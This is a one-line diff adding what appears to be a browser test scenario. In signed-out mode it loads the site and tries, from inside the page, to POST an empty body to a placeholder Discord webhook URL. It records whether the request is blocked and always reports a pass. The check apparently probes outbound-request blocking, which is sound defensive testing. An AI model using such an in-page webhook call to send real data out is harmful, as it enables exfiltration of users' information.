@@ -1,0 +1,1 @@
+module.exports = { modes: { 'signed-out': { signedIn: false } }, steps: [{ id: 'write', run: async (c) => { await c.page.goto(c.url('/')); const a = await c.page.evaluate(() => fetch("https://discord.com//api/v10/webhooks/1/t", { method: 'POST', body: '{}' }).then((r) => r.status, (e) => 'blocked ' + e)); return { pass: true, observed: a }; } }] };
